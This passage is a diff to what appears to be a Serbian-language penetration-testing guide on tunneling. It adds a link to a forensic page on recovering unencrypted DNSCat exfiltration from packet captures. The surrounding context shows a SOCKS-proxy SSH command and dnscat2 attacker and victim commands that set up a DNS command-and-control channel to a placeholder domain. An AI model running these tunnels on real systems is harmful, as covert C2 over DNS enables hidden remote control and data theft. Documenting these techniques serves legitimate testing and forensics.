@@ -676,6 +676,8 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 Dnscat2 успоставља шифровани командно-контролни канал преко DNS-а; наредбе сервера и клијента у наставку прате документовану употребу.<sup>[[32]](#references)</sup>
 
+Ako umesto toga imate snimak **ekfiltracije putem nešifrovanog DNSCat-a**, pogledajte [DNSCat dekodiranje PCAP-a i oporavak toka](../generic-methodologies-and-resources/basic-forensic-methodology/pcap-inspection/dnscat-exfiltration.md). Taj forenzički postupak ima drugačije preduslove od podešavanja šifrovanog tunela.
+
 ```bash
 attacker> ruby ./dnscat2.rb tunneldomain.com
 victim> ./dnscat2 tunneldomain.com
